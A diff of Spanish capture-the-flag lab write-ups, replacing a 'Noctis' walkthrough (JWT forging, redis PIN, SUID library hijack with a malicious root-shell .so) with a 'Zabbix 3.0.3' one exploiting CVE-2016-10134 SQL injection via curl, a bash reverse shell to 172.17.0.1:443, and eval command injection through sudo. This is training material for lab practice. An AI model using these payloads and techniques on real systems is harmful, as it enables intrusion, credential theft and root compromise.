@@ -1,439 +1,181 @@
-# Noctis
+# Zabbix
 
-**Dificultad:** Media
+**Dificultad:** Medio
+
+***
 
 ### Reconocimiento
 
-Empezamos con un escaneo completo de puertos:
+Se comprueba conectividad con el objetivo y se realiza un escaneo de servicios para identificar la superficie expuesta.
 
 ```bash
-sudo nmap -p- -sS --open --min-rate 1000 -n -vvv -Pn 172.17.0.2 -oG allPorts
+ping -c 1 172.17.0.2
+nmap -sVC -p22,80,3306,10050,10051 -oN targeted 172.17.0.2
 ```
 
-Resultado:
+El escaneo revela SSH (22), la interfaz web de Zabbix sobre Apache 2.4.33 (80), MariaDB 10.3.23 (3306) y los puertos propios del agente y trapper de Zabbix (10050/10051). La página principal confirma el producto y la versión 3.0.3.
 
-```
-22/tcp open  ssh
-80/tcp open  http
-```
-
-Enumeramos versiones y scripts:
+Se enumeran directorios para localizar rutas conocidas de la aplicación:
 
 ```bash
-sudo nmap -p22,80 -sVC -vvv 172.17.0.2 -oN targeted
+ffuf -c -u http://172.17.0.2/FUZZ -w /usr/share/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-lowercase-2.3-medium.txt -fs 3189
 ```
 
-Hallazgos:
+Aparecen los directorios típicos del frontend (`images`, `js`, `styles`, `fonts`, `locale`, `conf`, `include`, `app`, `local`, `server-status`), coherentes con una instalación estándar de Zabbix.
 
-```
-22/tcp open  ssh     OpenSSH 9.6p1 Ubuntu 3ubuntu13.19 (Ubuntu Linux; protocol 2.0)
-80/tcp open  http    nginx
-|_http-title: NOCTIS Systems — Orbital Intelligence
-```
+Al entrar en la web, podemos iniciar sesión como guest y extraer la versión de Zabbix: 3.0.3
 
-La web corre sobre **nginx** y muestra una landing corporativa. Lanzamos `whatweb`:
+Con la versión identificada, se buscan exploits públicos:
 
 ```bash
-whatweb -v http://172.17.0.2:80
+searchsploit zabbix 3.0.3
+searchsploit -m 40353
 ```
 
-```
-Title    : NOCTIS Systems — Orbital Intelligence
-Summary  : HTML5, HTTPServer[nginx], nginx, Script
-```
-
-La enumeración de directorios con `ffuf` devuelve siempre `200` con tamaño `2747` bytes (página comodín). Filtramos por tamaño:
-
-```bash
-ffuf -c -u "http://172.17.0.2/FUZZ" \
-  -w /usr/share/wordlists/seclists/Discovery/Web-Content/DirBuster-2007_directory-list-lowercase-2.3-medium.txt \
-  -e .php,.py,.html,.txt,.bak,.zip,.json \
-  -fs 2747
-```
-
-No obtenemos rutas relevantes. Pasamos a inspeccionar el código fuente de la página principal.
-
-#### Análisis del código fuente
-
-En el HTML de `http://172.17.0.2/` encontramos un comentario revelador:
-
-```html
-<!--
-  ============================================================
-  bundle: noctis-relic-4.7.x
-  nota integración: el arte heredado de esta landing queda sellado en
-  /static/img/hero.jpg; el digest se verifica con la clave del turno
-  nocturno  ("midnight"). el vhost del panel legacy no se publica en
-  los DNS internos por decisión del SOC — se firma por aparte.
-  ============================================================
--->
-```
-
-Pistas extraídas:
-
-* Imagen con contenido oculto: `/static/img/hero.jpg`.
-* Posible contraseña de esteganografía: `midnight`.
-* Existe un **vhost de un panel legacy** no publicado en DNS.
+Se localiza la inyección SQL en `latest.php` (CVE-2016-10134), que afecta a Zabbix 2.2.x y 3.0.x anteriores a 3.0.4 y permite atacar sin autenticación cuando el modo invitado está habilitado.
 
 ### Explotación
 
-#### Extracción con steghide
-
-Descargamos la imagen y comprobamos su tipo:
+Se accede al frontend como `guest` (hay que extraer los últimos 16 bits de la cookie de sesión y modificar el campo sid en la consulta) y se confirma la inyección SQL en el parámetro `toggle_ids[]` de `latest.php` usando una función `updatexml()` para provocar errores que reflejen el resultado de la subconsulta:
 
 ```bash
-wget http://172.17.0.2/static/img/hero.jpg
-file hero.jpg
+curl 'http://172.17.0.2/latest.php?output=ajax&sid=427d70c7e9cbbfa5&favobj=toggle&toggle_open_state=1&toggle_ids[]=updatexml(0,concat(0xa,user()),0)' --globoff
 ```
 
-```
-hero.jpg: JPEG image data, JFIF standard 1.01
-```
-
-Extraemos el contenido oculto con `steghide` usando la contraseña `midnight`:
+El mensaje `XPATH syntax error: 'zabbix@localhost'` confirma la ejecución de la subconsulta. Se enumeran las bases de datos mediante `information_schema.schemata`:
 
 ```bash
-steghide extract -sf hero.jpg -p midnight
+curl 'http://172.17.0.2/latest.php?output=ajax&sid=427d70c7e9cbbfa5&favobj=toggle&toggle_open_state=1&toggle_ids[]=updatexml(0,concat(0xa,(SELECT schema_name FROM information_schema.schemata LIMIT 0,1)),0)' --globoff
 ```
 
-```
-wrote extracted data to "hint.txt".
-```
-
-Contenido:
+Iterando con `LIMIT 1,1` y `LIMIT 2,1` se obtienen `information_schema`, `test` y `zabbix`. Se confirma la base de datos de la aplicación y se enumeran los usuarios:
 
 ```bash
-cat hint.txt
+curl 'http://172.17.0.2/latest.php?output=ajax&sid=427d70c7e9cbbfa5&favobj=toggle&toggle_open_state=1&toggle_ids[]=updatexml(0,concat(0xa,(SELECT alias FROM zabbix.users LIMIT 0,1)),0)' --globoff
+curl 'http://172.17.0.2/latest.php?output=ajax&sid=427d70c7e9cbbfa5&favobj=toggle&toggle_open_state=1&toggle_ids[]=updatexml(0,concat(0xa,(SELECT alias FROM zabbix.users LIMIT 1,1)),0)' --globoff
 ```
 
-```
-side-channel legacy activo
-vhost de ops: admin.noctis
-stack auth del panel: JWT HS256 (LEGADO)
-la clave de firma se rota... o se cracks.
-```
-
-Nuevas pistas:
-
-* Vhost del panel: `admin.noctis`.
-* Autenticación basada en **JWT HS256** (legado).
-* La clave de firma es crackeable.
-
-#### Acceso al panel legacy
-
-Añadimos el vhost a `/etc/hosts`:
+Se obtienen `Admin` y `guest`. Se extraen los hashes de contraseña:
 
 ```bash
-sudo nano /etc/hosts
+curl 'http://172.17.0.2/latest.php?output=ajax&sid=427d70c7e9cbbfa5&favobj=toggle&toggle_open_state=1&toggle_ids[]=updatexml(0,concat(0xa,(SELECT passwd FROM zabbix.users LIMIT 0,1)),0)' --globoff
+curl 'http://172.17.0.2/latest.php?output=ajax&sid=427d70c7e9cbbfa5&favobj=toggle&toggle_open_state=1&toggle_ids[]=updatexml(0,concat(0xa,(SELECT passwd FROM zabbix.users LIMIT 1,1)),0)' --globoff
 ```
 
-```
-172.17.0.2 admin.noctis
-```
-
-Accedemos al panel:
+`Admin` devuelve `6d207ba8a718aebe3e59478197216ba` y `guest` devuelve `d41d8cd98f00b204e9800998ecf8427`, ambos truncados a 31 caracteres por el límite del buffer de error de `updatexml`. El hash de `guest` corresponde al MD5 de cadena vacía, por lo que no es aprovechable. El de `Admin` se completa extrayendo el carácter 32 con `SUBSTRING`:
 
 ```bash
-curl -s -i http://admin.noctis/admin/login
+curl 'http://172.17.0.2/latest.php?output=ajax&sid=427d70c7e9cbbfa5&favobj=toggle&toggle_open_state=1&toggle_ids[]=updatexml(0,concat(0xa,SUBSTRING((SELECT passwd FROM zabbix.users LIMIT 0,1),32,1)),0)' --globoff
 ```
 
-Es una pantalla de login. Probamos cualquier credencial y el servidor responde emitiendo un JWT de invitado:
-
-```
-[+] verification queue engaged.
-[+] legacy scope token issued:
-
-eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4iLCJyb2xlIjoiZ3Vlc3QiLCJ0aWVyIjoibGVnYWN5Iiwibm90ZSI6Im9wZXJhdG9yIGNsZWFyYW5jZSBwZW5kaW5nIGF1ZGl0IGFwcHJvdmFsIn0.nrK8iqym3wi1P5pXJKjHnWk1Lei-PFo4Vf_-Gn5jW6s
-
-[*] tier: guest — el SOC debe re-firmar para tier admin.
-```
-
-Aunque el login "falla", **el servidor emite un JWT de invitado** firmado con HS256. Decodificamos el payload:
+La contraseña de `Admin` seguramente fue diseñada para evitar el atajo de credenciales por defecto, de modo que el cracking del hash no es la vía prevista. Se extrae en su lugar la sesión activa de `Admin` desde la tabla `sessions`:
 
 ```bash
-echo 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4iLCJyb2xlIjoiZ3Vlc3QiLCJ0aWVyIjoibGVnYWN5Iiwibm90ZSI6Im9wZXJhdG9yIGNsZWFyYW5jZSBwZW5kaW5nIGF1ZGl0IGFwcHJvdmFsIn0.nrK8iqym3wi1P5pXJKjHnWk1Lei-PFo4Vf_-Gn5jW6s' \
-  | cut -d. -f2 \
-  | base64 -d 2>/dev/null
+curl 'http://172.17.0.2/latest.php?output=ajax&sid=427d70c7e9cbbfa5&favobj=toggle&toggle_open_state=1&toggle_ids[]=updatexml(0,concat(0xa,(SELECT sessionid FROM zabbix.sessions WHERE userid=1 LIMIT 0,1)),0)' --globoff
 ```
 
-```json
-{"user":"admin","role":"guest","tier":"legacy","note":"operator clearance pending audit approval"}
+El `sessionid` es un hash de 32 caracteres, por lo que se reconstruye con `SUBSTRING` en dos extracciones de 16 caracteres (offset 1 y 17). Con el valor completo se accede al panel como `Admin` reemplazando la cookie `zbx_sessionid`.
+
+Desde el panel de administración, en `Administration → Scripts`, se crea un script con el comando de reverse shell:
+
+```
+bash -c "bash -i >& /dev/tcp/172.17.0.1/443 0>&1"
 ```
 
-El token tiene `role: guest` y `tier: legacy`. El mensaje dice que el SOC debe re-firmar para tier admin. Como la clave HS256 es débil, la crackeamos y forjamos nuestro propio token.
-
-#### Crackeo del secreto HS256
-
-Guardamos el token y lo crackeamos con `hashcat` (modo 16500):
+Se ejecuta contra el host local y se recibe la conexión en el puerto 443:
 
 ```bash
-echo 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4iLCJyb2xlIjoiZ3Vlc3QiLCJ0aWVyIjoibGVnYWN5Iiwibm90ZSI6Im9wZXJhdG9yIGNsZWFyYW5jZSBwZW5kaW5nIGF1ZGl0IGFwcHJvdmFsIn0.nrK8iqym3wi1P5pXJKjHnWk1Lei-PFo4Vf_-Gn5jW6s' > jwt.txt
-
-hashcat -m 16500 jwt.txt top12000.txt
+nc -lvnp 443
 ```
 
-Resultado:
-
-```
-...n5jW6s:midnight
-Status...........: Cracked
-```
-
-El secreto de firma es **`midnight`**, la misma contraseña del steghide. Coincide con la pista del HTML (`clave del turno nocturno ("midnight")`).
-
-#### Forjado del token de admin
-
-Con el secreto en mano, creamos un token nuevo con `role: admin` y `tier: admin` usando `PyJWT`:
-
-```python
-import jwt, time
-
-secret = "midnight"
-
-payload = {"user":"admin","role":"admin","tier":"admin","note":"operator clearance pending audit approval"}
-
-token = jwt.encode(payload, secret, algorithm="HS256")
-print(token)
-```
-
-Token forjado obtenido:
-
-```
-eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4iLCJyb2xlIjoiYWRtaW4iLCJ0aWVyIjoiYWRtaW4iLCJub3RlIjoib3BlcmF0b3IgY2xlYXJhbmNlIHBlbmRpbmcgYXVkaXQgYXBwcm92YWwifQ.xHJMjaZ3ecoGno3X9GIlHFrXu6CuTVn3dtl_3ffe_Xo
-```
-
-#### Uso del token contra el panel
-
-Inspeccionando las cookies del panel con DevTools (`F12` → **Application** → **Cookies** → `http://admin.noctis`) vemos que la cookie de sesión se llama **`noctauth`**. Sustituimos su valor por el token forjado:
-
-```js
-document.cookie = "noctauth=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4iLCJyb2xlIjoiYWRtaW4iLCJ0aWVyIjoiYWRtaW4iLCJub3RlIjoib3BlcmF0b3IgY2xlYXJhbmNlIHBlbmRpbmcgYXVkaXQgYXBwcm92YWwifQ.xHJMjaZ3ecoGno3X9GIlHFrXu6CuTVn3dtl_3ffe_Xo; path=/";
-```
-
-Con el token de admin en la cookie `noctauth` accedemos al panel de administración.
+La sesión resultante corre como el usuario `zabbix` (uid 102), que es el usuario con el que se ejecuta `zabbix_server`.
 
 ### Escalada de privilegios
 
-#### Enumeración inicial
-
-Como `www-data` empezamos enumerando vectores típicos de escalada: procesos, capabilities y usuarios con home:
+Con la shell como `zabbix`, se revisa la configuración del servidor de Zabbix:
 
 ```bash
-ps aux
-getcap -r / 2>/dev/null
-cat /etc/passwd | grep "/home"
+cat /etc/zabbix/zabbix_server.conf
 ```
 
-Del listado de procesos destacan dos cosas:
-
-```
-redis         20  ... redis-server 127.0.0.1:6379
-www-data     140  ... python3 /opt/web/admin.py
-www-data     141  ... python3 /opt/web/main.py
-```
-
-Y de las capabilities:
-
-```
-/usr/bin/noctgate cap_setgid,cap_setuid=ep
-```
-
-Dos elementos llaman la atención:
-
-* **`/usr/bin/noctgate`** con `cap_setgid,cap_setuid=ep`. Es un binario al que se le han concedido capabilities para cambiar de UID/GID, es decir, está pensado para "saltar" a otro usuario. Es el primer vector a investigar.
-* Un **redis local** escuchando en `127.0.0.1:6379` que, por el contexto de la máquina (vimos `admin.py` y `main.py`), podría contener secretos.
-
-#### Análisis de `noctgate`
-
-Ejecutamos el binario sin argumentos para ver qué hace:
+El archivo expone las credenciales de la base de datos (`DBUser=zabbix`, `DBPassword=zabbix`). En el home del usuario aparece una nota que apunta a la tabla de scripts:
 
 ```bash
-/usr/bin/noctgate
+cat /home/zabbix/.nota2.txt
 ```
 
-```
-╭──────────────────────────────────────────╮
-│   NIGHT GATE v1.3 · NOCTIS SYSTEMS 0x2A  │
-│   canal operator → contexto NOC (nova)   │
-╰──────────────────────────────────────────╯
-
-[noctgate] montando canal seguro...
-[noctgate] PIN de ciclo actual: 1234
-[noctgate] PIN rechazado.
-[noctgate] pista SOC: el pin rota por ciclo — el actual reside en el VAULT (redis-local), no aqui.
-```
-
-El binario:
-
-* Pide un **PIN** por `stdin`.
-* Si es correcto, salta al contexto de la operadora **`nova`**.
-* Si falla, imprime una pista muy concreta: **el PIN rota por ciclo y el actual reside en el VAULT (redis-local)**.
-
-Se descarta el brute force y el reversing puro: la solución es **leer el PIN de redis y pasárselo al binario**.
-
-Para confirmar el comportamiento, revisamos las cadenas del binario:
+La nota indica `mysql -uzabbix -pzabbix no veas la tabla script`. Se accede a MariaDB con esas credenciales:
 
 ```bash
-strings -a /usr/bin/noctgate | grep -Ei 'pin|nova|vault|redis|gate|exec'
+mysql -uzabbix -pzabbix
 ```
 
-Aparecen referencias a `setresuid`, `setresgid`, `chdir /home/nova`, `execl`, `bash`, `nova@noctis` y el mensaje del VAULT. Todo encaja: el binario hace `setresuid`/`setresgid` a `nova`, monta el entorno y lanza una shell. La única pieza que falta es el PIN correcto.
+Y se consulta la tabla `scripts` en la base de datos `zabbix`:
 
-#### Consulta a redis
+```sql
+use zabbix;
+select * from scripts;
+```
 
-Sabiendo que el PIN está en redis y que redis escucha en `127.0.0.1:6379`, lo consultamos directamente desde la propia shell (no hace falta forwarding: estamos en la misma máquina que redis):
+Entre los scripts aparece uno de mantenimiento cuyo comando lee un secreto y lo usa para autenticarse por SSH como `operador`:
+
+```
+sshpass -p "$(cat /var/lib/zabbix/enc/.agent_healthcheck_secret)" ssh -o StrictHostKeyChecking=no operador@127.0.0.1 'sudo /usr/local/bin/agent_healthcheck.sh restart' 2>&1
+```
+
+El archivo referenciado está en el home de `zabbix`, por lo que es legible directamente desde la shell:
 
 ```bash
-redis-cli -h 127.0.0.1 -p 6379 ping
-redis-cli -h 127.0.0.1 -p 6379 keys '*'
+cat /var/lib/zabbix/enc/.agent_healthcheck_secret
 ```
 
-```
-PONG
-1) "vault:gate:pin:cur"
-2) "flag:prod:root:pending"
-3) "backup:shadow:2024"
-4) "audit:0xF1:journal"
-5) "fleet:vnt-771"
-6) "vault:creds:nova:main"
-7) "vault:note:ops"
-8) "fleet:vnt-014"
-```
-
-La primera clave, `vault:gate:pin:cur`, es exactamente lo que busca `noctgate`. Leemos su valor:
+Se obtiene `Qz7mVr2KpT9x`, que es la contraseña del usuario `operador`. Con ella se cambia de usuario:
 
 ```bash
-redis-cli -h 127.0.0.1 -p 6379 get vault:gate:pin:cur
+su operador
 ```
 
-```
-"noct-7714-void"
-```
-
-#### www-data → nova
-
-Introducimos el PIN en `noctgate`:
+Ya como `operador`, se revisa el home y la nota interna:
 
 ```bash
-/usr/bin/noctgate
-# PIN: noct-7714-void
+pwd
+ls
+cat nota3.txt
 ```
 
-```
-[noctgate] PIN aceptado. puenteando a contexto de operadora NOC...
-nova@noctis:~$
-```
-
-Ya somos `nova`:
+La nota indica que el equipo de supervisión tiene una consola de mantenimiento local, que el archivo de configuración pertenece al mismo grupo y que el token está en él. Se lee la configuración de la consola:
 
 ```bash
-id
-# uid=1001(nova) gid=1001(nova) groups=1001(nova)
+cat /opt/zbx-admin-console/console.conf
 ```
 
-> La clave `vault:creds:nova:main` (`n0v4-xr-7734`) es la contraseña de `nova` para `su`/SSH, pero no fue necesaria al usar el PIN.
-
-#### nova → root (library hijacking sobre `voidaudit`)
-
-Enumeramos binarios SUID:
+Se obtiene `TOKEN=f3c8a91b6e0d4772`. El servicio escucha en `127.0.0.1:9001` y ejecuta una shell como el usuario `supervisor` tras validar el token:
 
 ```bash
-find / -type f -perm -4000 2>/dev/null
+nc 127.0.0.1 9001
 ```
 
-```
-...
-/usr/bin/voidaudit
-```
-
-`voidaudit` es SUID root:
+Se envía el token y se obtiene una shell como `supervisor` (uid 1002). La nota del home de `supervisor` confirma el mecanismo de herencia de descriptores, pero el avance real está en los privilegios sudo del usuario:
 
 ```bash
-ls -l /usr/bin/voidaudit
+sudo -l
 ```
 
-```
--rwsr-xr-x 1 root root 16424 Oct 13 16:31 /usr/bin/voidaudit
-```
-
-Al ejecutarlo, carga una librería custom:
+`supervisor` puede ejecutar sin contraseña como root el script `/usr/local/sbin/zbx-svc-ctl.sh`. Se revisa su contenido:
 
 ```bash
-ldd /usr/bin/voidaudit
+cat /usr/local/sbin/zbx-svc-ctl.sh
 ```
 
-```
-libnoctsec.so => /opt/noctis/lib/libnoctsec.so (0x...)
-```
-
-Comprobamos los permisos del directorio y de la librería:
+El script recibe un nombre de servicio y lo pasa a `supervisorctl` mediante `eval`, sin sanear la variable. Eso permite inyectar comandos adicionales. Se aprovecha pasando un nombre de servicio seguido de una shell:
 
 ```bash
-ls -l /opt/noctis/lib/
+sudo -u root /usr/local/sbin/zbx-svc-ctl.sh "whoami; bash"
 ```
 
-```
--rw-r--r-- 1 nova nova 15648 Oct 13 16:31 libnoctsec.so
-```
-
-La librería pertenece a `nova`, así que **podemos sobrescribirla**. Cuando `voidaudit` (SUID root) se ejecute, cargará nuestra versión maliciosa y la ejecutará **como root**. El propio binario lo insinúa al ejecutarse:
-
-```
-[0xF8] shim re-firmado (no recompilado) por nova (delegación de parcheo)
-```
-
-Creamos una librería maliciosa. La función de constructor (`__attribute__((constructor))`) se ejecuta al cargar la librería, antes de `main`, con los privilegios del binario (root):
-
-```c
-#include <stdio.h>
-#include <stdlib.h>
-#include <unistd.h>
-
-__attribute__((constructor))
-static void pwn(void) {
-    setuid(0);
-    setgid(0);
-    setenv("PATH", "/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin", 1);
-    system("/bin/bash -p");
-}
-
-void noctsec_boot(void) {
-    setuid(0);
-    setgid(0);
-    system("/bin/bash -p");
-}
-```
-
-Compilamos como shared library:
+`supervisorctl` falla al intentar reiniciar el servicio inexistente `whoami`, pero la segunda instrucción se ejecuta como root. Dentro de la shell resultante, `whoami` devuelve `root`, completando la escalada.
 
 ```bash
-gcc -shared -fPIC -o libnoctsec.so evil.c
-```
-
-En nuestra máquina atacante servimos la librería:
-
-```bash
-python3 -m http.server 8000
-```
-
-Desde la shell de `nova`:
-
-```bash
-cd /opt/noctis/lib/
-wget http://172.17.0.1:8000/libnoctsec.so
-mv libnoctsec.so libnoctsec.so.bak   # backup del original
-mv libnoctsec.so.1 libnoctsec.so
-```
-
-Ejecutamos el SUID:
-
-```bash
-/usr/bin/voidaudit
-```
-
-```
-root@noctis:/opt/noctis/lib# whoami
+whoami
 root
 ```
-
-¡Somos **root**!
